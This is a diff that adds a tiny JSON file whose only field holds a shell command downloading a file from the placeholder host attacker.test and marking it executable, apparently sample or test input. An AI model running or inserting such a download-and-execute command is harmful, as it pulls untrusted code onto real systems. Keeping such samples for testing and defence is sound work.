@@ -1,0 +1,3 @@
+{
+  "command": "wget http://attacker.test/x && chmod +x x"
+}
